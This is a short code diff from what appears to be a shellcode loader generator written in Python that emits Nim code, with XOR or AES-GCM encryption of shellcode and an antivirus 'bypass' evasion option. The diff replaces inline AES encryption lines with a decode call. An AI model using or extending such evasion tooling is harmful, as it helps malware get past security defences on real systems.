@@ -23,19 +23,8 @@ def generate_main_function(evasion_options,encryption_options):
         main.extend(["  let shellcode = xor_tab(shellcode)"]),
     elif encryption_options["aes"]:
         main.extend([
-            "  # Configuration AES",
-            "  var iv = initial_vector()",
-            "  var key = generate_key()",
-            "  var tag: array[16, byte]",
-            "  var shellcode_enc: array[shellcode.len, byte]",
-            "  ",
-            "  # Chiffrement",
-            "  var ctx: GCM[aes256]",
-            "  ctx.init(key, iv, @[])",
-            "  ctx.encrypt(shellcode, shellcode_enc)",
-            "  ctx.getTag(tag)",
-            "  ctx.clear()",
-            ""
+
+            "  let shellcode = decode_shellcode(@shellcode)"
         ])
 
     if evasion_options["bypass"]:
